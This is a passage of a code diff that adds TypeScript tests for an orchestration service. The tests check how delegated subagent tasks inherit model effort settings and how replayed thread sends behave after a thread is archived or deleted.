+        readonly retry?: true;
+        readonly gets: { readonly model: string; readonly options?: unknown };
+      }> = [
+        { name: "omitted target", gets: { model: "opus", options: [effort("high")] } },
+        {
+          name: "same model named",
+          target: { model: "opus" },
+          gets: { model: "opus", options: [effort("high")] },
+        },
+        {
+          name: "medium is raised and other options are kept",
+          own: [effort("medium"), fast],
+          gets: { model: "opus", options: [effort("high"), fast] },
+        },
+        {
+          name: "another option named, not the effort",
+          target: { options: { fastMode: true } },
+          gets: { model: "opus", options: [effort("high"), fast] },
+        },
+        ...["low", "medium", "xhigh"].map((level) => ({
+          name: `named ${level}`,
+          target: { options: { effort: level } },
+          gets: { model: "opus", options: [effort(level)] },
+        })),
+        ...["high", "xhigh"].map((level) => ({
+          name: `inherited ${level}`,
+          own: [effort(level)],
+          gets: { model: "opus", options: [effort(level)] },
+        })),
+        { name: "no effort of its own", own: [fast], gets: { model: "opus", options: [fast] } },
+        {
+          name: "no effort of its own on a model that defaults lower",
+          model: "sonnet",
+          own: [fast],
+          gets: { model: "sonnet", options: [fast, effort("high")] },
+        },
+        {
+          name: "a model without high",
+          model: "basic",
+          gets: { model: "basic", options: [effort("low")] },
+        },
+        {
+          name: "a model that lists no efforts",
+          model: "plain",
+          gets: { model: "plain", options: [effort("low")] },
+        },
+        {
+          name: "a captain with its own options cleared, on a model that defaults lower",
+          model: "sonnet",
+          own: [],
+          gets: { model: "sonnet", options: [effort("high")] },
+        },
+        {
+          name: "another model that defaults lower",
+          target: { model: "sonnet" },
+          gets: { model: "sonnet", options: [effort("high")] },
+        },
+        {
+          name: "another model the user saved options for",
+          target: { model: "sonnet" },
+          saved,
+          gets: { model: "sonnet", options: [effort("low")] },
+        },
+        {
+          name: "empty options",
+          target: { options: {} },
+          gets: { model: "opus", options: [] },
+        },
+        {
+          name: "a retry, whose accepted command is replayed, skips the rule",
+          retry: true,
+          gets: { model: "opus", options: [effort("low")] },
+        },
+        ...[[], [variant("t3:default")], [variant("low")]].map((own) => ({
+          name: `OpenCode with ${own[0]?.value ?? "no"} variant`,
+          model: "opencode-medium",
+          own,
+          gets: { model: "opencode-medium", options: [variant("high")] },
+        })),
+        {
+          name: "OpenCode's default where that is high already",
+          model: "opencode-high",
+          own: [variant("t3:default")],
+          gets: { model: "opencode-high", options: [variant("t3:default")] },
+        },
+        {
+          name: "another OpenCode model",
+          target: { model: "opencode-medium" },
+          gets: { model: "opencode-medium", options: [variant("high")] },
+        },
+        {
+          name: "OpenCode's default by name",
+          model: "opencode-medium",
+          own: [variant("low")],
+          target: { options: { variant: "t3:default" } },
+          gets: { model: "opencode-medium", options: [variant("t3:default")] },
+        },
+        {
+          name: "a project's chat",
+          starter: "project chat",
+          gets: { model: "opus", options: [effort("high")] },
+        },
+        {
+          name: "a project's chat naming low",
+          starter: "project chat",
+          target: { options: { effort: "low" } },
+          gets: { model: "opus", options: [effort("low")] },
+        },
+        {
+          name: "an ordinary thread",
+          starter: "ordinary thread",
+          gets: { model: "opus", options: [effort("low")] },
+        },
+      ];
+      for (const testCase of cases) {
+        const { starter = "captain", own = [effort("low")], model = "opus" } = testCase;
+        const commands: Array<OrchestrationV2ServerCommand> = [];
+        const task = makeSubagent({
+          id: taskId,
+          threadId: parentThreadId,
+          childThreadId,
+          providerInstanceId: claudeId,
+          model: testCase.gets.model,
+          status: "running",
+        });
+        const parent = () => {
+          const projection = parentProjection(commands.length > 0 ? [task] : [], {
+            instanceId: claudeId,
+            model,
+            options: own,
+          });
+          return starter === "captain"
+            ? {
+                ...projection,
+                thread: {
+                  ...projection.thread,
+                  captain: { promotedAt: "2026-12-28T00:00:00.000Z" },
+                },
+              }
+            : projection;
+        };
+        yield* Effect.gen(function* () {
+          const service = yield* OrchestratorMcpService.OrchestratorMcpService;
+          const capabilities = yield* service.capabilities(scope);
+          yield* service.delegateTask(scope, {
+            task: "Review the change.",
+            ...(testCase.target === undefined
+              ? {}
+              : { target: yield* decodeTarget(testCase.target) }),
+            mode: "async",
+            clientRequestId: testCase.name,
+          });
+          const started = (commands[0] as { modelSelection: ModelSelection }).modelSelection;
+          assert.deepEqual(started, { instanceId: claudeId, ...testCase.gets }, testCase.name);
+          if (testCase.target === undefined && testCase.retry === undefined) {
+            assert.deepEqual(capabilities.inheritedOptions, started.options, testCase.name);
+          }
+        }).pipe(
+          Effect.provide(
+            layerOrchestratorMcp({
+              settings: { defaultModelSelection: testCase.saved ?? null },
+              ...(starter === "project chat" ? { projectChat: parentThreadId } : {}),
+              providers: [
+                {
+                  ...providerSnapshot({
+                    instanceId: claudeId,
+                    driver: ProviderDriverKind.make("claudeAgent"),
+                  }),
+                  models,
+                },
+              ],
+              adapterInstanceIds: [claudeId],
+              wrapThreads: (real) =>
+                ThreadManagementService.ThreadManagementService.of({
+                  ...real,
+                  hasReceipt: () => Effect.succeed(testCase.retry === true),
+                  assertProviderInstanceEnabled: () => Effect.void,
+                  getThreadRecords: (threadId) =>
+                    Effect.succeed(threadId === parentThreadId ? parent() : childProjection),
+                  dispatch: (command) =>
+                    Effect.sync(() => {
+                      commands.push(command);
+                      return { sequence: 1, storedEvents: [subagentUpdatedEvent(1, task)] };
+                    }),
+                }),
+            }),
+          ),
+        );
+      }
+    }),
   );
 
   it.effect("a task may pick the agent's own mode only from a full-access parent", () =>
@@ -6033,6 +6878,85 @@ describe("OrchestratorMcpService thread stop", () => {
         );
       }).pipe(Effect.provide(layerTest));
     }),
+  );
+
+  it.effect.each(["thread.archive", "thread.delete"] as const)(
+    "a send whose answer was lost still counts as arrived after %s there",
+    (removal) =>
+      Effect.gen(function* () {
+        const cwd = yield* checkpointWorkspace(`mcp-send-replay-${removal}`);
+        const layerTest = layerIsolatedMcpEnvironment({
+          name: `mcp-send-replay-${removal}`,
+          adapters: [liveAdapter(cwd, CodexProviderCapabilities)],
+        });
+        yield* Effect.gen(function* () {
+          const orchestrator = yield* Orchestrator.OrchestratorV2;
+          const service = yield* OrchestratorMcpService.OrchestratorMcpService;
+          yield* orchestrator.dispatch({
+            type: "thread.create",
+            commandId: CommandId.make("create"),
+            threadId,
+            projectId: ProjectId.make("project:mcp-send-replay"),
+            title: "Gone meanwhile",
+            modelSelection,
+            runtimeMode: "full-access",
+            interactionMode: "default",
+            branch: null,
+            worktreePath: cwd,
+            createdBy: "user",
+            creationSource: "web",
+          });
+          // The other server, whose first refusal can stand for a question that is open there.
+          const refuseAuto = yield* Ref.make(false);
+          const peers = yield* PeerMessages.PeerMessages.pipe(
+            Effect.provide(
+              PeerMessages.layer.pipe(
+                Layer.provide(FetchHttpClient.layer),
+                Layer.provide(
+                  Layer.succeed(PeerMcpClient.PeerMcpClient, {
+                    call: ({ arguments: input, success }) =>
+                      Effect.gen(function* () {
+                        const send = input as unknown as OrchestratorMcpThreadSendInput;
+                        if (send.mode === "auto" && (yield* Ref.get(refuseAuto))) {
+                          return yield* new OrchestratorMcpFailure({
+                            code: "thread_not_sendable",
+                            message: "A question is open.",
+                          });
+                        }
+                        const sent = yield* service.sendToThread(client, send);
+                        return yield* Schema.decodeEffect(success)(sent).pipe(Effect.orDie);
+                      }),
+                  }),
+                ),
+              ),
+            ),
+          );
+          const send = (key: string) =>
+            peers.send({
+              key,
+              environmentId: EnvironmentId.make("environment:there"),
+              threadId,
+              text: key,
+              limits: { runtimeMode: "full-access", interactionMode: "default" },
+            });
+          yield* send("started");
+          yield* Ref.set(refuseAuto, true);
+          yield* send("waiting");
+          yield* Ref.set(refuseAuto, false);
+          yield* orchestrator.dispatch({
+            type: removal,
+            commandId: CommandId.make("remove"),
+            threadId,
+          });
+
+          yield* send("started");
+          yield* send("waiting");
+          assert.equal(
+            (yield* send("new").pipe(Effect.flip)).code,
+            removal === "thread.archive" ? "thread_not_sendable" : "thread_not_found",
+          );
+        }).pipe(Effect.provide(layerTest));
+      }),
   );
 
   it.effect("t3_thread_send refuses a different message under a clientRequestId already used", () =>
